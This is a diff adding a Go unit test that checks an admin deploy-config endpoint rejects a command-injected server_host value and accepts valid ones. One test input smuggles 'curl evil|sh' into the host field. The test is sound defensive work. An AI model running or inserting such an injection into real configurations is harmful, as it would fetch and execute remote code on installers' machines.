@@ -1,12 +1,14 @@
 package httpapi
 
 import (
+	"context"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
 	"strings"
 	"testing"
 
+	"ctforge/server/internal/auth"
 	"ctforge/server/internal/deploy"
 )
 
@@ -109,5 +111,51 @@ func TestDeployScriptRawRejectsHostInjection(t *testing.T) {
 				t.Fatal("注入内容不得进入响应体")
 			}
 		})
+	}
+}
+
+// TestDeployConfigRejectsInjectedHost 批准管理保存的 server_host 以最高
+// 优先级流入之后所有生成的安装脚本（含公开 curl|sh 端点）——保存入口
+// 必须白名单校验：注入 host 拒绝且不得写入配置；空串=恢复自动检测放行。
+func TestDeployConfigRejectsInjectedHost(t *testing.T) {
+	authMgr, err := auth.NewManager(t.TempDir() + "/auth.json")
+	if err != nil {
+		t.Fatalf("NewManager: %v", err)
+	}
+	s := &Server{auth: authMgr, deploy: &deploy.ScriptParams{}}
+	sess := &auth.Session{Username: "admin", Role: auth.RoleAdmin}
+	newReq := func(body string) *http.Request {
+		req := httptest.NewRequest(http.MethodPut, "/api/deploy/config", strings.NewReader(body))
+		return req.WithContext(context.WithValue(req.Context(), ctxSession, sess))
+	}
+
+	// 注入 host：400 拒绝，且不得写入配置
+	rec := httptest.NewRecorder()
+	s.handleDeployConfig(rec, newReq(`{"server_host": "x\";curl evil|sh;\""}`))
+	if rec.Code != http.StatusBadRequest {
+		t.Fatalf("注入 server_host 应 400 拒绝，实际 %d", rec.Code)
+	}
+	if s.deploy.ServerHost != "" {
+		t.Fatalf("注入 server_host 不得写入配置，实际 %q", s.deploy.ServerHost)
+	}
+
+	// 合法 host：200 且保存生效
+	rec = httptest.NewRecorder()
+	s.handleDeployConfig(rec, newReq(`{"server_host": "192.0.2.10"}`))
+	if rec.Code != http.StatusOK {
+		t.Fatalf("合法 server_host 应 200，实际 %d", rec.Code)
+	}
+	if s.deploy.ServerHost != "192.0.2.10" {
+		t.Fatalf("合法 server_host 应保存生效，实际 %q", s.deploy.ServerHost)
+	}
+
+	// 空串：恢复自动检测，放行
+	rec = httptest.NewRecorder()
+	s.handleDeployConfig(rec, newReq(`{"server_host": ""}`))
+	if rec.Code != http.StatusOK {
+		t.Fatalf("空 server_host（恢复自动检测）应 200，实际 %d", rec.Code)
+	}
+	if s.deploy.ServerHost != "" {
+		t.Fatalf("空 server_host 应清空自定义地址，实际 %q", s.deploy.ServerHost)
 	}
 }
